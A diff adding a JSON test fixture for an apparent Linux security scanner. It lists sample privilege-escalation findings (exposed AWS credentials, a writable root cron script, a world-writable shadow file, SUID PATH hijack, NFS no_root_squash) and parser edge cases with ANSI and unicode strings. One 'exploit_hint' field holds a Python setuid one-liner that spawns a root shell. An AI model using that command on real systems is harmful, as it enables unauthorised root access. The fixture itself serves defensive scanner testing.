@@ -1,0 +1,2886 @@
+{
+  "scan_time": "2026-01-01T00:00:00Z",
+  "target_user": "tester",
+  "target_scan_path": "/tmp/talaria-fixture",
+  "audit_mode": false,
+  "secrets": [
+    {
+      "path": "/home/tester/.aws/credentials",
+      "type": "AWS Credentials",
+      "risk_level": "CRITICAL",
+      "remediation": "chmod 0600 /home/tester/.aws/credentials",
+      "compliance_tag": "CIS-6.2.10"
+    },
+    {
+      "path": "/tmp/\u001b[31mANSI_ESCAPE_PAYLOAD\u001b[0m",
+      "type": "multi-line\npayload\twith\rcarriage-return",
+      "risk_level": "HIGH",
+      "remediation": "unicode-payload-प्रमाणीकरण-🔥-тест",
+      "compliance_tag": "CIS-EDGE"
+    },
+    {
+      "path": "/tmp/long_path",
+      "type": "XXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXX",
+      "risk_level": "MEDIUM",
+      "remediation": "truncate long strings",
+      "compliance_tag": "CIS-LONG"
+    },
+    {
+      "path": "/home/tester/.aws/credentials",
+      "type": "AWS Credentials",
+      "risk_level": "high",
+      "remediation": "chmod 0600 /home/tester/.aws/credentials",
+      "compliance_tag": "CIS-6.2.10"
+    },
+    {
+      "path": "/home/tester/.aws/credentials",
+      "type": "AWS Credentials",
+      "risk_level": "HIGH (confirmed)",
+      "remediation": "chmod 0600 /home/tester/.aws/credentials",
+      "compliance_tag": "CIS-6.2.10"
+    },
+    {
+      "path": "/home/tester/.aws/credentials",
+      "type": "AWS Credentials",
+      "risk_level": "Critical",
+      "remediation": "chmod 0600 /home/tester/.aws/credentials",
+      "compliance_tag": "CIS-6.2.10"
+    },
+    {
+      "path": "/home/tester/.aws/credentials",
+      "type": "AWS Credentials",
+      "risk_level": "",
+      "remediation": "chmod 0600 /home/tester/.aws/credentials",
+      "compliance_tag": "CIS-6.2.10"
+    },
+    {
+      "path": "/home/tester/.aws/credentials",
+      "type": "AWS Credentials",
+      "risk_level": "unknown",
+      "remediation": "chmod 0600 /home/tester/.aws/credentials",
+      "compliance_tag": "CIS-6.2.10"
+    }
+  ],
+  "secret_content": [
+    {
+      "path": "/var/www/html/.env",
+      "snippet": "DB_PASSWORD=supersecret",
+      "remediation": "Move secrets to secret manager",
+      "compliance_tag": "CIS-6.2.10"
+    }
+  ],
+  "capabilities": [
+    {
+      "path": "/usr/bin/python3.10",
+      "capabilities": "cap_setuid+ep",
+      "is_dangerous": true,
+      "exploit_hint": "python3 -c 'import os; os.setuid(0); os.system(\"/bin/sh\")'",
+      "remediation": "setcap -r /usr/bin/python3.10",
+      "compliance_tag": "CIS-6.1.15"
+    }
+  ],
+  "cron_jobs": [
+    {
+      "owner": "root",
+      "schedule": "* * * * *",
+      "command": "/usr/local/bin/backup.sh",
+      "is_root_job": true,
+      "is_privileged_job": true,
+      "is_dangerous": true,
+      "risk_level": "CRITICAL",
+      "reason": "Root cron job executes writable script",
+      "cron_file": "/etc/crontab",
+      "remediation": "chmod 0700 /usr/local/bin/backup.sh",
+      "compliance_tag": "CIS-5.1.2"
+    },
+    {
+      "owner": "root",
+      "schedule": "* * * * *",
+      "command": "/usr/local/bin/backup.sh",
+      "is_root_job": true,
+      "is_privileged_job": true,
+      "is_dangerous": true,
+      "risk_level": "high",
+      "reason": "Root cron job executes writable script",
+      "cron_file": "/etc/crontab",
+      "remediation": "chmod 0700 /usr/local/bin/backup.sh",
+      "compliance_tag": "CIS-5.1.2"
+    },
+    {
+      "owner": "root",
+      "schedule": "* * * * *",
+      "command": "/usr/local/bin/backup.sh",
+      "is_root_job": true,
+      "is_privileged_job": true,
+      "is_dangerous": true,
+      "risk_level": "HIGH (confirmed)",
+      "reason": "Root cron job executes writable script",
+      "cron_file": "/etc/crontab",
+      "remediation": "chmod 0700 /usr/local/bin/backup.sh",
+      "compliance_tag": "CIS-5.1.2"
+    },
+    {
+      "owner": "root",
+      "schedule": "* * * * *",
+      "command": "/usr/local/bin/backup.sh",
+      "is_root_job": true,
+      "is_privileged_job": true,
+      "is_dangerous": true,
+      "risk_level": "Critical",
+      "reason": "Root cron job executes writable script",
+      "cron_file": "/etc/crontab",
+      "remediation": "chmod 0700 /usr/local/bin/backup.sh",
+      "compliance_tag": "CIS-5.1.2"
+    },
+    {
+      "owner": "root",
+      "schedule": "* * * * *",
+      "command": "/usr/local/bin/backup.sh",
+      "is_root_job": true,
+      "is_privileged_job": true,
+      "is_dangerous": true,
+      "reason": "Root cron job executes writable script",
+      "cron_file": "/etc/crontab",
+      "remediation": "chmod 0700 /usr/local/bin/backup.sh",
+      "compliance_tag": "CIS-5.1.2"
+    },
+    {
+      "owner": "root",
+      "schedule": "* * * * *",
+      "command": "/usr/local/bin/backup.sh",
+      "is_root_job": true,
+      "is_privileged_job": true,
+      "is_dangerous": true,
+      "risk_level": "unknown",
+      "reason": "Root cron job executes writable script",
+      "cron_file": "/etc/crontab",
+      "remediation": "chmod 0700 /usr/local/bin/backup.sh",
+      "compliance_tag": "CIS-5.1.2"
+    }
+  ],
+  "file_permissions": [
+    {
+      "path": "/etc/shadow",
+      "permissions": "-rw-rw-rw-",
+      "owner": "root",
+      "is_world_writable": true,
+      "is_group_writable": false,
+      "is_world_readable": true,
+      "can_write": true,
+      "is_dangerous": true,
+      "issue": "World-writable shadow file",
+      "remediation": "chmod 0640 /etc/shadow",
+      "compliance_tag": "CIS-6.1.3"
+    }
+  ],
+  "file_perms_exploit": [
+    {
+      "path": "/usr/local/bin/suid_Wrapper",
+      "owner": "root",
+      "owner_uid": 0,
+      "group": "root",
+      "group_gid": 0,
+      "permissions": "-rwsr-xr-x",
+      "has_suid": true,
+      "has_sgid": false,
+      "has_sticky_bit": false,
+      "is_dangerous": true,
+      "exploit_method": "PATH Hijack",
+      "potential_attack_vector": "Relative binary invocation: service",
+      "relative_path_commands": [
+        "service"
+      ],
+      "current_user_uid": 1000,
+      "remediation": "Use absolute paths in SUID binary",
+      "compliance_tag": "CIS-6.1.13"
+    }
+  ],
+  "network_connections": [
+    {
+      "protocol": "tcp",
+      "local_addr": "127.0.0.1",
+      "local_port": 6379,
+      "remote_addr": "0.0.0.0",
+      "remote_port": 0,
+      "state": "LISTEN",
+      "pid": 1042,
+      "process_name": "redis-server",
+      "is_dangerous": true,
+      "risk_level": "HIGH",
+      "reason": "Internal loopback listener running as root",
+      "remediation": "Bind with authentication",
+      "compliance_tag": "CIS-2.2.1"
+    },
+    {
+      "protocol": "tcp",
+      "local_addr": "127.0.0.1",
+      "local_port": 6379,
+      "remote_addr": "0.0.0.0",
+      "remote_port": 0,
+      "state": "LISTEN",
+      "pid": 1042,
+      "process_name": "redis-server",
+      "is_dangerous": true,
+      "risk_level": "high",
+      "reason": "Internal loopback listener running as root",
+      "remediation": "Bind with authentication",
+      "compliance_tag": "CIS-2.2.1"
+    },
+    {
+      "protocol": "tcp",
+      "local_addr": "127.0.0.1",
+      "local_port": 6379,
+      "remote_addr": "0.0.0.0",
+      "remote_port": 0,
+      "state": "LISTEN",
+      "pid": 1042,
+      "process_name": "redis-server",
+      "is_dangerous": true,
+      "risk_level": "HIGH (confirmed)",
+      "reason": "Internal loopback listener running as root",
+      "remediation": "Bind with authentication",
+      "compliance_tag": "CIS-2.2.1"
+    },
+    {
+      "protocol": "tcp",
+      "local_addr": "127.0.0.1",
+      "local_port": 6379,
+      "remote_addr": "0.0.0.0",
+      "remote_port": 0,
+      "state": "LISTEN",
+      "pid": 1042,
+      "process_name": "redis-server",
+      "is_dangerous": true,
+      "risk_level": "Critical",
+      "reason": "Internal loopback listener running as root",
+      "remediation": "Bind with authentication",
+      "compliance_tag": "CIS-2.2.1"
+    },
+    {
+      "protocol": "tcp",
+      "local_addr": "127.0.0.1",
+      "local_port": 6379,
+      "remote_addr": "0.0.0.0",
+      "remote_port": 0,
+      "state": "LISTEN",
+      "pid": 1042,
+      "process_name": "redis-server",
+      "is_dangerous": true,
+      "risk_level": "",
+      "reason": "Internal loopback listener running as root",
+      "remediation": "Bind with authentication",
+      "compliance_tag": "CIS-2.2.1"
+    },
+    {
+      "protocol": "tcp",
+      "local_addr": "127.0.0.1",
+      "local_port": 6379,
+      "remote_addr": "0.0.0.0",
+      "remote_port": 0,
+      "state": "LISTEN",
+      "pid": 1042,
+      "process_name": "redis-server",
+      "is_dangerous": true,
+      "risk_level": "unknown",
+      "reason": "Internal loopback listener running as root",
+      "remediation": "Bind with authentication",
+      "compliance_tag": "CIS-2.2.1"
+    }
+  ],
+  "nfs_exports": [
+    {
+      "path": "/srv/nfs",
+      "exported_to": "*",
+      "options": "rw,sync,no_root_squash",
+      "has_no_root_squash": true,
+      "has_no_all_squash": false,
+      "is_writable": true,
+      "is_dangerous": true,
+      "risk_summary": "CRITICAL",
+      "remediation": "Replace no_root_squash with root_squash in /etc/exports",
+      "compliance_tag": "CIS-2.2.7"
+    },
+    {
+      "path": "/srv/nfs",
+      "exported_to": "*",
+      "options": "rw,sync,no_root_squash",
+      "has_no_root_squash": true,
+      "has_no_all_squash": false,
+      "is_writable": true,
+      "is_dangerous": true,
+      "risk_summary": "high",
+      "remediation": "Replace no_root_squash with root_squash in /etc/exports",
+      "compliance_tag": "CIS-2.2.7"
+    },
+    {
+      "path": "/srv/nfs",
+      "exported_to": "*",
+      "options": "rw,sync,no_root_squash",
+      "has_no_root_squash": true,
+      "has_no_all_squash": false,
+      "is_writable": true,
+      "is_dangerous": true,
+      "risk_summary": "HIGH (confirmed)",
+      "remediation": "Replace no_root_squash with root_squash in /etc/exports",
+      "compliance_tag": "CIS-2.2.7"
+    },
+    {
+      "path": "/srv/nfs",
+      "exported_to": "*",
+      "options": "rw,sync,no_root_squash",
+      "has_no_root_squash": true,
+      "has_no_all_squash": false,
+      "is_writable": true,
+      "is_dangerous": true,
+      "risk_summary": "Critical",
+      "remediation": "Replace no_root_squash with root_squash in /etc/exports",
+      "compliance_tag": "CIS-2.2.7"
+    },
+    {
+      "path": "/srv/nfs",
+      "exported_to": "*",
